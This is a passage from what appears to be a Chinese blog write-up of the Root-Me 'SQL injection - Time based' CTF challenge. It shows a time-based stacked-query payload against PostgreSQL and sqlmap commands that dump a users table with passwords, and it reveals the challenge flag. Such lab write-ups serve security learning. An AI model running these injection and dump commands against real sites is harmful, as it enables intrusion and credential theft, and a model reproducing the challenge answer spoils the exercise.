+    Title: PostgreSQL > 8.1 stacked queries (comment)
+    Payload: action=member&member=2;SELECT PG_SLEEP(5)--
+---
+[10:06:26] [INFO] the back-end DBMS is PostgreSQL
+web application technology: Nginx
+back-end DBMS: PostgreSQL
+[10:06:26] [INFO] fetching columns for table 'users' in database 'public'
+[10:06:27] [WARNING] time-based comparison requires larger statistical model, please wait.............................. (done)
+[10:06:56] [WARNING] it is very important to not stress the network connection during usage of time-based payloads to prevent potential disruptions
+6
+[10:07:06] [INFO] retrieved: id
+[10:07:31] [INFO] retrieved: int4
+[10:08:21] [INFO] retrieved: username
+[10:09:51] [INFO] retrieved: varchar
+[10:11:09] [INFO] retrieved: firstname
+[10:12:52] [INFO] retrieved: varchar
+[10:14:10] [INFO] retrieved: lastname
+[10:15:41] [INFO] retrieved: varchar
+[10:17:00] [INFO] retrieved: email
+[10:17:55] [INFO] retrieved: varchar
+[10:22:02] [INFO] retrieved: password
+[10:23:42] [INFO] retrieved: varchar
+Database: public
+Table: users
+[6 columns]
++-----------+---------+
+| Column    | Type    |
++-----------+---------+
+| email     | varchar |
+| firstname | varchar |
+| id        | int4    |
+| lastname  | varchar |
+| password  | varchar |
+| username  | varchar |
++-----------+---------+
+
+[10:25:00] [INFO] fetched data logged to text files under 'C:\Users\Administrator\AppData\Local\sqlmap\output\challenge01.root-me.org'
+
+[*] ending @ 10:25:00 /2019-03-17/<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-time-based/imgs/10.png"></p>
+<hr>
+<h3 id="获得表数据"><a href="#获得表数据" class="headerlink" title="获得表数据"></a>获得表数据</h3><p>得到表 <code>users</code> 的所有列名后，就可以通过 sqlmap 的 <code>-C</code> 参数指定这些列，再通过 <code>--dump</code> 得到每列的数据：</p>
+<pre class="line-numbers language-shell"><code class="language-shell">S:\04_work\BurpSuite>sqlmap.py -r C:\Users\ADMINI~1\AppData\Local\Temp\\1552787207472.req --proxy socks5://127.0.0.1:1080 --time-sec=5 -D public -T users -C id,email,usermame,password,firstname,lastname --dump
+        ___
+       __H__
+ ___ ___["]_____ ___ ___  {1.3.3.23#dev}
+|_ -| . ["]     | .'| . |
+|___|_  [,]_|_|_|__,|  _|
+      |_|V...       |_|   http://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 10:29:48 /2019-03-17/
+
+[10:29:48] [INFO] parsing HTTP request from 'C:\Users\ADMINI~1\AppData\Local\Temp\\1552787207472.req'
+[10:29:48] [INFO] resuming back-end DBMS 'postgresql'
+[10:29:48] [INFO] testing connection to the target URL
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: member (GET)
+    Type: stacked queries
+    Title: PostgreSQL > 8.1 stacked queries (comment)
+    Payload: action=member&member=2;SELECT PG_SLEEP(5)--
+---
+[10:29:49] [INFO] the back-end DBMS is PostgreSQL
+web application technology: Nginx
+back-end DBMS: PostgreSQL
+[10:29:49] [INFO] fetching entries of column(s) 'email, firstname, id, lastname, password, usermame' for table 'users' in database 'public'
+[10:29:49] [INFO] fetching number of column(s) 'email, firstname, id, lastname, password, usermame' entries for table 'users' in database 'public'
+[10:29:49] [WARNING] time-based comparison requires larger statistical model, please wait.............................. (done)
+[10:30:13] [WARNING] it is very important to not stress the network connection during usage of time-based payloads to prevent potential disruptions
+3
+[10:30:35] [WARNING] (case) time-based comparison requires reset of statistical model, please wait.............................. (done)
+[10:30:45] [INFO] retrieved: ycam@sqlitimebased.com
+[10:35:34] [INFO] retrieved: Yann
+[10:36:25] [INFO] retrieved: 1
+[10:36:37] [INFO] retrieved: MAC
+[10:37:09] [INFO] retrieved: T!m3B@s3DSQL!
+[10:40:23] [INFO] retrieved:
+[10:40:25] [INFO] retrieved: jsilver@sqlitimebased.com
+[10:45:40] [INFO] retrieved: John
+[10:46:37] [INFO] retrieved: 2
+[10:46:51] [INFO] retrieved: SILVER
+[10:48:05] [INFO] retrieved: J0hNG0lDeN
+[10:50:32] [INFO] retrieved:
+[10:50:34] [INFO] retrieved: jsparow@sqlitimebased.com
+[10:55:25] [INFO] retrieved: Jack
+[10:56:09] [INFO] retrieved: 3
+[10:56:23] [INFO] retrieved: SPAROW
+[10:57:41] [INFO] retrieved: Sp@r0WKr@K3n
+[11:00:38] [INFO] retrieved:
+Database: public
+Table: users
+[3 entries]
++----+---------------------------+----------+---------------+-----------+----------+
+| id | email                     | usermame | password      | firstname | lastname |
++----+---------------------------+----------+---------------+-----------+----------+
+| 1  | ycam@sqlitimebased.com    | <blank>  | T!m3B@s3DSQL! | Yann      | MAC      |
+| 2  | jsilver@sqlitimebased.com | <blank>  | J0hNG0lDeN    | John      | SILVER   |
+| 3  | jsparow@sqlitimebased.com | <blank>  | Sp@r0WKr@K3n  | Jack      | SPAROW   |
++----+---------------------------+----------+---------------+-----------+----------+
+
+[11:00:41] [INFO] table 'public.users' dumped to CSV file 'C:\Users\Administrator\AppData\Local\sqlmap\output\challenge01.root-me.org\dump\public\users.csv'
+[11:00:41] [INFO] fetched data logged to text files under 'C:\Users\Administrator\AppData\Local\sqlmap\output\challenge01.root-me.org'
+
+[*] ending @ 11:00:41 /2019-03-17/<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></blank></blank></blank></code></pre>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-time-based/imgs/11.png"></p>
+<hr>
+<h2 id="完成挑战"><a href="#完成挑战" class="headerlink" title="完成挑战"></a>完成挑战</h2><p>从获得的表数据来看，虽然得到了所有用户的 <code>password</code>，但是 <code>username</code> 一列是空的，换言之我们同样不知道哪个用户是哪个密码。</p>
+<p>但是 <a target="_blank" rel="noopener" href="http://challenge01.root-me.org/web-serveur/ch40/?action=memberlist">http://challenge01.root-me.org/web-serveur/ch40/?action=memberlist</a> 这个页面早就告诉了我们每个用户名和其 id 的对应关系了，其中 <code>admin</code> 的 id 是 1 ，所以其密码是 <code>T!m3B@s3DSQL!</code> 。</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-time-based/imgs/12.png"></p>
+<p>登陆后得知 <code>admin</code> 的密码就是 flag ，完成挑战。</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-time-based/imgs/13.png"></p>
+<hr>
+<h2 id="答案下载"><a href="#答案下载" class="headerlink" title="答案下载"></a>答案下载</h2><ul>
+<li>payload: <a href="./payload">下载</a></li>
+<li>flag: <a href="./flagzip">下载</a></li>
+</ul>
+<blockquote>
+<p>flag 下载后的 flagzip 的文件需要手动更改后缀为 <code>*.zip</code>，然后解压即可（为了避免直接刷答案）</p>
+</blockquote>
+<script>
+        document.querySelectorAll('.github-emoji')
+          .forEach(el => {
+            if (!el.dataset.src) { return; }
+            const img = document.createElement('img');
+            img.style = 'display:none !important;';
+            img.src = el.dataset.src;
+            img.addEventListener('error', () => {
+              img.remove();
+              el.style.color = 'inherit';
+              el.style.backgroundImage = 'none';
+              el.style.background = 'none';
+            });
+            img.addEventListener('load', () => {
+              img.remove();
+            });
+            document.body.appendChild(img);
+          });
+      </script></div>
+    
+    <div id="article-extras">
+      
+
+  <section class="reprint" id="reprint-statement" aria-labelledby="reprint-title">
+    <h2 id="reprint-title">转载声明</h2>
+    <p>作者 <a href="/about/">EXP</a></p>
+    <p>原文 <a data-canonical href="https://exp-blog.com/safe/ctf/rootme/web-server/sql-injection-time-based/">https://exp-blog.com/safe/ctf/rootme/web-server/sql-injection-time-based/</a></p>
+    
+      <p>本文采用 <a target="_blank" href="https://creativecommons.org/licenses/by/4.0/deed.zh" rel="license noopener">CC BY 4.0</a>。</p>
+    
+  </section>
+
+
+      
+        
+        
+          <section class="reward" aria-labelledby="reward-title">
+            <h2 id="reward-title">你的赏识是我前进的动力</h2>
+            <div class="reward-tabs" role="tablist" aria-label="打赏方式">
+              
+                <button type="button" role="tab" id="reward-tab-alipay"
+                  aria-controls="reward-panel-alipay" aria-selected="true"
+                  tabindex="0" data-reward-method="alipay">支付宝</button>
+              
+                <button type="button" role="tab" id="reward-tab-wechat"
+                  aria-controls="reward-panel-wechat" aria-selected="false"
+                  tabindex="-1" data-reward-method="wechat">微信</button>
+              
+                <button type="button" role="tab" id="reward-tab-kofi"
+                  aria-controls="reward-panel-kofi" aria-selected="false"
+                  tabindex="-1" data-reward-method="kofi">Coffee</button>
+              
+            </div>
+            
+              <div role="tabpanel" id="reward-panel-alipay" aria-labelledby="reward-tab-alipay" >
+                <img src="/medias/reward/alipay.png" alt="支付宝打赏二维码" loading="lazy">
+                <p class="reward-label">支付宝</p>
+              </div>
+            
+              <div role="tabpanel" id="reward-panel-wechat" aria-labelledby="reward-tab-wechat" hidden>
+                <img src="/medias/reward/wechat.png" alt="微信打赏二维码" loading="lazy">
+                <p class="reward-label">微信</p>
+              </div>
+            
+              <div role="tabpanel" id="reward-panel-kofi" aria-labelledby="reward-tab-kofi" hidden>
+                <img src="/medias/reward/kofi.png" alt="Coffee打赏二维码" loading="lazy">
+                <p class="reward-label">Coffee</p>
+              </div>
+            
+          </section>
+        
+      
+      
+
+  <aside class="ad-card" aria-label="广告">
+    <span class="ad-label">广告</span>
+    <div class="ad-content">
+    
+      <ins class="adsbygoogle" style="display:block" data-ad-client="ca-pub-4642672915857408"
+        data-ad-slot="1280613842" data-ad-format="auto" data-full-width-responsive="true"></ins>
+      <script>(window.adsbygoogle = window.adsbygoogle || []).push({});</script>
+    
+    </div>
+  </aside>
+
+
+      
+        
+<section id="comments" data-repo="lyy289065406/exp-blog"
+  data-issue-term="/safe/ctf/rootme/web-server/sql-injection-time-based/" >
+  <h2>评论</h2>
+  
+  <div class="comment-actions">
+    <a href="https://github.com/lyy289065406/exp-blog/issues/new?title=%2Fsafe%2Fctf%2Frootme%2Fweb-server%2Fsql-injection-time-based%2F&amp;body=%E3%80%90Root-Me%E3%80%91%20SQL%20injection%20-%20Time%20based%0A%0Ahttps%3A%2F%2Fexp-blog.com%2Fsafe%2Fctf%2Frootme%2Fweb-server%2Fsql-injection-time-based%2F" target="_blank" rel="noopener">在 GitHub 发表评论</a>
+    <a href="https://github.com/lyy289065406/exp-blog/issues?q=%22%2Fsafe%2Fctf%2Frootme%2Fweb-server%2Fsql-injection-time-based%2F%22" target="_blank" rel="noopener">查看讨论归档</a>
+  </div>
+  <div id="comment-widget"></div>
+</section>
+
+      
+    </div>
+  </article>
+  
+    <aside class="toc" id="outline">
+      <h2>本文目录</h2>
+      <div id="outline-body"><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%89%8D%E8%A8%80"><span class="toc-text">前言</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E7%A1%AE%E8%AE%A4%E6%B3%A8%E5%85%A5%E7%82%B9"><span class="toc-text">确认注入点</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%9E%84%E9%80%A0%E9%80%9A%E7%94%A8-payload"><span class="toc-text">构造通用 payload</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%B8%83%E5%B0%94%E6%B3%A8%E5%85%A5-%E4%BA%8C%E5%88%86%E6%B3%95%E8%8E%B7%E5%8F%96%E6%95%B0%E6%8D%AE%E5%BA%93%E4%BF%A1%E6%81%AF"><span class="toc-text">布尔注入 + 二分法获取数据库信息</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%8F%AF%E9%80%89%EF%BC%9A%E8%AE%BE%E7%BD%AE-sqlmap-%E4%BB%A3%E7%90%86"><span class="toc-text">可选：设置 sqlmap 代理</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E9%80%9A%E8%BF%87-sqlmap-%E8%8E%B7%E5%8F%96%E6%95%B0%E6%8D%AE%E5%BA%93%E4%BF%A1%E6%81%AF"><span class="toc-text">通过 sqlmap 获取数据库信息</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E8%8E%B7%E5%BE%97%E6%89%80%E6%9C%89%E6%95%B0%E6%8D%AE%E5%BA%93%E6%A8%A1%E5%BC%8F%E5%90%8D%E7%A7%B0"><span class="toc-text">获得所有数据库模式名称</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E8%8E%B7%E5%BE%97%E5%BD%93%E5%89%8D%E7%9A%84%E6%95%B0%E6%8D%AE%E5%BA%93%E6%A8%A1%E5%BC%8F"><span class="toc-text">获得当前的数据库模式</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E8%8E%B7%E5%BE%97%E5%BD%93%E5%89%8D%E6%95%B0%E6%8D%AE%E5%BA%93%E6%A8%A1%E5%BC%8F%E4%B8%AD%E7%9A%84%E6%89%80%E6%9C%89%E8%A1%A8%E5%90%8D"><span class="toc-text">获得当前数据库模式中的所有表名</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E8%8E%B7%E5%BE%97%E6%8C%87%E5%AE%9A%E8%A1%A8%E7%9A%84%E8%A1%A8%E7%BB%93%E6%9E%84"><span class="toc-text">获得指定表的表结构</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E8%8E%B7%E5%BE%97%E8%A1%A8%E6%95%B0%E6%8D%AE"><span class="toc-text">获得表数据</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%AE%8C%E6%88%90%E6%8C%91%E6%88%98"><span class="toc-text">完成挑战</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E7%AD%94%E6%A1%88%E4%B8%8B%E8%BD%BD"><span class="toc-text">答案下载</span></a></li></ol></div>
+    </aside>
+  
+</div>
+</main>
+    </div>
+  </div>
+  <footer class="statusbar"><span>眈眈探求</span><span>UTF-8 · Markdown · <a target="_blank" rel="noopener" href="https://github.com/lyy289065406/exp-blog">GitHub</a></span></footer>
+  
+    <section id="wechat-card" popover="auto" aria-labelledby="wechat-card-title">
+      <div class="wechat-card-heading"><h2 id="wechat-card-title">关注微信公众号</h2><button id="wechat-close" type="button" aria-label="关闭微信二维码" popovertarget="wechat-card" popovertargetaction="hide">×</button></div>
+      <img src="/images/logo/exp-blog-wechat.jpg" alt="微信公众号二维码" loading="lazy">
+      <p>微信扫一扫，关注公众号</p>
+    </section>
+  
+  <dialog id="search" aria-labelledby="search-title" data-index="/workspace-search.json">
+    <form method="dialog"><h2 id="search-title">搜索文章</h2><button>关闭</button></form>
+    <input id="query" type="search" aria-label="搜索关键词" placeholder="文章标题、分类、标签">
+    <p id="search-status" role="status"></p>
+    <div id="results"></div>
+  </dialog>
+  <dialog id="image-preview" aria-label="大图预览">
+    <form method="dialog" class="image-preview-controls">
+      <a id="image-preview-original" target="_blank" rel="noopener">打开原图</a>
+      <button autofocus>关闭</button>
+    </form>
+    <img id="image-preview-content" alt="">
+  </dialog>
+  <script src="/workspace.js?v=02aedc4e75b3" defer></script>
+  
+</body>
+</html>
